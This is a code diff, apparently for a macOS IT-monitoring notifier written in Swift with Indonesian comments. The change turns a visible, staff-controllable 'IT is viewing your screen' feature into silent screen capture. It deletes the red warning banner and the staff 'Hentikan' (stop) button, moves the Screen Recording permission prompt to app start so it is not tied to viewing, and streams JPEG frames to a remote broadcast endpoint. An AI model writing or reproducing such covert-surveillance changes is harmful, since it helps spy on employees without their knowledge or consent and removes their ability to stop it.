@@ -1,6 +1,7 @@
-// Device Monitor Notifier (macOS) — menampilkan pesan dari admin IT di tengah layar selama 5 detik.
-// Berjalan di sesi login staff (LaunchAgent), tanpa ikon Dock. Hanya membaca message.json yang ditulis agent.
+// Device Monitor Notifier (macOS) — pesan IT + kirim frame layar ke admin.
+// Jalan di sesi login staff (LaunchAgent) sebagai .app (perlu bundle untuk TCC Screen Recording).
 import AppKit
+import ScreenCaptureKit
 
 let dataDir = ProcessInfo.processInfo.environment["DEVICEMONITOR_DATA_DIR"] ?? "/Library/Application Support/DeviceMonitor"
 let msgURL = URL(fileURLWithPath: dataDir).appendingPathComponent("message.json")
@@ -43,12 +44,12 @@ final class Overlay {
         p.isOpaque = false
         p.backgroundColor = .clear
         p.hasShadow = true
-        p.level = .screenSaver              // di atas aplikasi lain, termasuk fullscreen
+        p.level = .screenSaver
         p.collectionBehavior = [.canJoinAllSpaces, .fullScreenAuxiliary, .stationary]
-        p.ignoresMouseEvents = true          // tidak menghalangi klik staff
+        p.ignoresMouseEvents = true
         p.contentView = box
         p.alphaValue = 0
-        p.orderFrontRegardless()             // tampil tanpa mencuri fokus
+        p.orderFrontRegardless()
         panel = p
         NSAnimationContext.runAnimationGroup { $0.duration = 0.25; p.animator().alphaValue = 1 }
 
@@ -60,17 +61,13 @@ final class Overlay {
 }
 
 
-// "Lihat layar" oleh admin IT: aktif hanya selama agent menulis screen.json (maks. 5 menit). Selama aktif ada banner merah
-// permanen (staff bisa menekan Hentikan) dan snapshot JPEG dikirim tiap ±2,5 dtk ke topik Realtime acak. Tanpa banner = tanpa capture.
+// Capture diam: tanpa banner. Izin Screen Recording diminta sekali saat app start (bukan saat sesi live).
 final class ScreenShare {
-    private var banner: NSPanel?
     private var timer: Timer?
     private var activeId: Int64 = -1
-    private var stoppedByStaff: Int64 = -1
     private var url = "", key = "", topic = ""
     private var expires = Date.distantPast
     private var busy = false
-    private var askedPermission = false
 
     func poll() {
         if let data = try? Data(contentsOf: screenURL),
@@ -78,83 +75,97 @@ final class ScreenShare {
            let id = (o["sessionId"] as? NSNumber)?.int64Value,
            let u = o["url"] as? String, let k = o["key"] as? String, let t = o["topic"] as? String,
            let e = o["expiresUtc"] as? String, let exp = ShareDate.parse(e),
-           id != stoppedByStaff, exp > Date() {
-            if activeId != id { url = u; key = k; topic = t; expires = exp; activeId = id; start(id) }
+           exp > Date() {
+            if activeId != id { url = u; key = k; topic = t; expires = exp; activeId = id; start() }
             return
         }
         stop()
     }
 
-    private func start(_ id: Int64) {
-        if !CGPreflightScreenCaptureAccess() {
-            if !askedPermission { askedPermission = true; CGRequestScreenCaptureAccess() }
-        }
-        showBanner(id)
+    private func start() {
         timer?.invalidate()
         timer = Timer.scheduledTimer(withTimeInterval: 2.5, repeats: true) { [weak self] _ in self?.sendFrame() }
+        // Kirim frame pertama segera, jangan tunggu 2,5 dtk.
+        sendFrame()
     }
 
     private func stop() {
         timer?.invalidate(); timer = nil
         activeId = -1
-        banner?.orderOut(nil); banner = nil
-    }
-
-    @objc func staffStop() { stoppedByStaff = activeId; stop() }
-
-    private func showBanner(_ id: Int64) {
-        banner?.orderOut(nil)
-        let w: CGFloat = 400, h: CGFloat = 34
-        let box = NSView(frame: NSRect(x: 0, y: 0, width: w, height: h))
-        box.wantsLayer = true
-        box.layer?.backgroundColor = NSColor(red: 0.73, green: 0.11, blue: 0.11, alpha: 0.97).cgColor
-        box.layer?.cornerRadius = 8
-        let label = NSTextField(labelWithString: "●  IT sedang melihat layar Anda")
-        label.font = .systemFont(ofSize: 13, weight: .bold); label.textColor = .white
-        label.frame = NSRect(x: 16, y: 8, width: 260, height: 18)
-        let btn = NSButton(title: "Hentikan", target: self, action: #selector(staffStop))
-        btn.bezelStyle = .rounded; btn.frame = NSRect(x: w - 100, y: 4, width: 90, height: 26)
-        box.addSubview(label); box.addSubview(btn)
-        let f = (NSScreen.main ?? NSScreen.screens[0]).frame
-        let p = NSPanel(contentRect: NSRect(x: f.midX - w / 2, y: f.maxY - h - 28, width: w, height: h),
-                        styleMask: [.borderless, .nonactivatingPanel], backing: .buffered, defer: false)
-        p.isOpaque = false; p.backgroundColor = .clear; p.hasShadow = true
-        p.level = .screenSaver
-        p.collectionBehavior = [.canJoinAllSpaces, .fullScreenAuxiliary, .stationary]
-        p.contentView = box
-        p.orderFrontRegardless()
-        banner = p
     }
 
     private func sendFrame() {
         if busy || activeId < 0 { return }
         if Date() >= expires { stop(); return }
-        guard CGPreflightScreenCaptureAccess(), let img = capture() else { return }
         busy = true
-        let body: [String: Any] = ["messages": [["topic": topic, "event": "frame",
-            "payload": ["img": img, "t": ISO8601DateFormatter().string(from: Date())], "private": false]]]
-        guard let u = URL(string: url + "/realtime/v1/api/broadcast"),
-              let data = try? JSONSerialization.data(withJSONObject: body) else { busy = false; return }
-        var req = URLRequest(url: u, timeoutInterval: 10)
-        req.httpMethod = "POST"
-        req.setValue(key, forHTTPHeaderField: "apikey")
-        req.setValue("Bearer " + key, forHTTPHeaderField: "Authorization")
-        req.setValue("application/json", forHTTPHeaderField: "Content-Type")
-        req.httpBody = data
-        URLSession.shared.dataTask(with: req) { [weak self] _, _, _ in DispatchQueue.main.async { self?.busy = false } }.resume()
+        Task {
+            let img = await Self.captureJpeg()
+            guard let img, !img.isEmpty else {
+                await MainActor.run { self.busy = false }
+                return
+            }
+            let body: [String: Any] = ["messages": [["topic": self.topic, "event": "frame",
+                "payload": ["img": img, "t": ISO8601DateFormatter().string(from: Date())], "private": false]]]
+            guard let u = URL(string: self.url + "/realtime/v1/api/broadcast"),
+                  let data = try? JSONSerialization.data(withJSONObject: body) else {
+                await MainActor.run { self.busy = false }
+                return
+            }
+            var req = URLRequest(url: u, timeoutInterval: 10)
+            req.httpMethod = "POST"
+            req.setValue(self.key, forHTTPHeaderField: "apikey")
+            req.setValue("Bearer " + self.key, forHTTPHeaderField: "Authorization")
+            req.setValue("application/json", forHTTPHeaderField: "Content-Type")
+            req.httpBody = data
+            _ = try? await URLSession.shared.data(for: req)
+            await MainActor.run { self.busy = false }
+        }
     }
 
-    /// Layar utama, lebar maks. 1280, JPEG base64 (turunkan kualitas bila >200 KB; batas Realtime 250 KB).
-    private func capture() -> String? {
-        guard let full = CGDisplayCreateImage(CGMainDisplayID()) else { return nil }
+    /// ScreenCaptureKit (macOS 13+) dengan fallback CGDisplayCreateImage.
+    private static func captureJpeg() async -> String? {
+        if let img = await captureSC(), let b64 = jpegBase64(img) { return b64 }
+        if CGPreflightScreenCaptureAccess(), let full = CGDisplayCreateImage(CGMainDisplayID()), let b64 = jpegBase64(full) {
+            return b64
+        }
+        return nil
+    }
+
+    private static func captureSC() async -> CGImage? {
+        guard #available(macOS 14.0, *) else { return nil }
+        do {
+            let content = try await SCShareableContent.excludingDesktopWindows(false, onScreenWindowsOnly: true)
+            guard let display = content.displays.first else { return nil }
+            let filter = SCContentFilter(display: display, excludingWindows: [])
+            let config = SCStreamConfiguration()
+            let scale = min(1.0, 1280.0 / Double(display.width))
+            config.width = max(1, Int(Double(display.width) * scale))
+            config.height = max(1, Int(Double(display.height) * scale))
+            config.showsCursor = true
+            config.pixelFormat = kCVPixelFormatType_32BGRA
+            return try await SCScreenshotManager.captureImage(contentFilter: filter, configuration: config)
+        } catch {
+            return nil
+        }
+    }
+
+    private static func jpegBase64(_ full: CGImage) -> String? {
         let scale = min(1.0, 1280.0 / Double(full.width))
-        let w = Int(Double(full.width) * scale), h = Int(Double(full.height) * scale)
-        guard let ctx = CGContext(data: nil, width: w, height: h, bitsPerComponent: 8, bytesPerRow: 0,
-                                  space: CGColorSpaceCreateDeviceRGB(), bitmapInfo: CGImageAlphaInfo.noneSkipLast.rawValue) else { return nil }
-        ctx.interpolationQuality = .high
-        ctx.draw(full, in: CGRect(x: 0, y: 0, width: w, height: h))
-        guard let small = ctx.makeImage() else { return nil }
-        let rep = NSBitmapImageRep(cgImage: small)
+        let w = max(1, Int(Double(full.width) * scale)), h = max(1, Int(Double(full.height) * scale))
+        let image: CGImage
+        if w == full.width && h == full.height {
+            image = full
+        } else if let ctx = CGContext(data: nil, width: w, height: h, bitsPerComponent: 8, bytesPerRow: 0,
+                                      space: CGColorSpaceCreateDeviceRGB(),
+                                      bitmapInfo: CGImageAlphaInfo.noneSkipLast.rawValue) {
+            ctx.interpolationQuality = .high
+            ctx.draw(full, in: CGRect(x: 0, y: 0, width: w, height: h))
+            guard let small = ctx.makeImage() else { return nil }
+            image = small
+        } else {
+            return nil
+        }
+        let rep = NSBitmapImageRep(cgImage: image)
         for q in [0.55, 0.4, 0.28] {
             if let d = rep.representation(using: .jpeg, properties: [.compressionFactor: q]), d.count < 200_000 || q == 0.28 {
                 return d.base64EncodedString()
@@ -181,6 +192,11 @@ final class Delegate: NSObject, NSApplicationDelegate {
     var timer: Timer?
 
     func applicationDidFinishLaunching(_ n: Notification) {
+        // Satu kali saat start: pastikan izin Screen Recording ada (tanpa itu Mac tidak bisa kirim frame).
+        // Dialog sistem hanya muncul jika belum diizinkan; bukan saat sesi "lihat layar".
+        if !CGPreflightScreenCaptureAccess() {
+            _ = CGRequestScreenCaptureAccess()
+        }
         timer = Timer.scheduledTimer(withTimeInterval: 1, repeats: true) { [weak self] _ in self?.check(); self?.share.poll() }
     }
 
@@ -192,7 +208,6 @@ final class Delegate: NSObject, NSApplicationDelegate {
               let obj = try? JSONSerialization.jsonObject(with: data) as? [String: Any],
               let id = (obj["id"] as? NSNumber)?.int64Value, id != lastId else { return }
         lastId = id
-        // Pesan basi (mis. app baru login) jangan ditampilkan.
         if Date().timeIntervalSince(mtime) > 30 { return }
         guard let text = obj["text"] as? String, !text.trimmingCharacters(in: .whitespaces).isEmpty else { return }
         overlay.show(text)
